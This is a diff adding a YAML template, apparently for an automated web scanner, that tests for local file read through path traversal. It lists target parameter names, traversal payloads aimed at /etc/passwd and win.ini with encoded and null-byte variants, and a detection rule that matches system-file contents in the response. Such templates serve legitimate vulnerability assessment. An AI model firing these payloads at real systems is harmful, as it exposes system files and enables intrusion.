@@ -1,0 +1,53 @@
+id: lfi-path-traversal-read
+vuln_class: lfi
+title: Local file read via path traversal in a file/path parameter
+tech_signature:
+  surface:
+  - file
+  - path
+  - page
+  - template
+  - doc
+  - download
+  - include
+  - view
+  - lang
+  - img
+  - load
+  backend:
+  - php
+  - java
+  - node
+  - python
+  - apache
+  - nginx
+injection_points:
+- in: query-param
+  field: file|path|page|doc|download|include|view|lang|img
+- in: path-segment
+  field: /files/{name}|/download/{name}
+payloads:
+- ../../../../etc/passwd
+- ..%2f..%2f..%2f..%2fetc%2fpasswd
+- '....//....//....//etc/passwd'
+- ../../../../windows/win.ini
+- /etc/passwd%00
+mutations:
+- url-encode
+- double-encode
+oracle:
+  type: data-exfil-match
+  signal: 'contents of a well-known OS file (root:x: from /etc/passwd, or [extensions]
+    from win.ini) are returned in the response, proving traversal outside the intended
+    directory'
+  detect:
+    known_file_marker_in_body: true
+    status_in:
+    - 200
+severity: high
+impact_class: true
+waf_bypass: false
+chaining: []
+sources:
+- corpus: payloadsallthethings
+  ref: File Inclusion/README.md
